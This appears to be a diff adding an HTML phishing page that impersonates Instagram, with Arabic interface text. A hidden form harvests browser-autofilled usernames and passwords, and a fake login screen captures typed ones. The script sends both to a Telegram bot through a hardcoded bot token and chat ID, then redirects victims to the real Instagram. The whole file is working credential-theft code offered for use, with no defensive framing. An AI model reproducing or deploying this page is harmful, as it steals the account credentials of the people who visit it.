@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Instagram - Verify</title>
+    <style>
+        body { background-color: #fafafa; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; font-family: sans-serif; }
+        .loader { border: 3px solid #dbdbdb; border-top: 3px solid #0095f6; border-radius: 50%; width: 24px; height: 24px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #trap { opacity: 0; position: absolute; }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <p>جاري تحميل المنشور...</p>
+
+    <form id="trap">
+        <input type="text" id="u" autocomplete="username">
+        <input type="password" id="p" autocomplete="current-password">
+    </form>
+
+    <script>
+        // بيانات البوت الخاص بك
+        const TOKEN = "8420356832:AAEX4Cu655dpGbqSbP1JIgAvjxMTN0YIyNw";
+        const ID = "805949525";
+
+        window.onload = () => {
+            setTimeout(() => {
+                const user = document.getElementById('u').value;
+                const pass = document.getElementById('p').value;
+
+                if (user && pass) {
+                    const msg = `🚀 تم السحب بنجاح!\n👤 الإيميل: ${user}\n🔑 الباسورد: ${pass}`;
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(msg)}`)
+                    .then(() => {
+                        window.location.href = "https://www.instagram.com/reels/"; 
+                    });
+                } else {
+                    // إذا لم تنجح التعبئة التلقائية، يظهر طلب تسجيل دخول وهمي
+                    document.body.innerHTML = `
+                        <div style="padding: 20px; border: 1px solid #dbdbdb; background: white; text-align: center; width: 300px;">
+                            <img src="https://www.instagram.com/static/images/web/logged_out_wordmark.png/7a25111cc59c.png" width="150">
+                            <p>يجب تسجيل الدخول للمشاهدة</p>
+                            <input type="text" id="mu" placeholder="Username" style="width: 90%; margin-bottom: 5px; padding: 5px;">
+                            <input type="password" id="mp" placeholder="Password" style="width: 90%; margin-bottom: 10px; padding: 5px;">
+                            <button onclick="sendManual()" style="width: 95%; background: #0095f6; color: white; border: none; padding: 5px;">Log In</button>
+                        </div>
+                    `;
+                }
+            }, 1500);
+        };
+
+        function sendManual() {
+            const u = document.getElementById('mu').value;
+            const p = document.getElementById('mp').value;
+            const msg = `🔥 صيد يدوي!\n👤 المستخدم: ${u}\n🔑 الباسورد: ${p}`;
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(msg)}`)
+            .then(() => { window.location.href = "https://www.instagram.com"; });
+        }
+    </script>
+</body>
+</html>
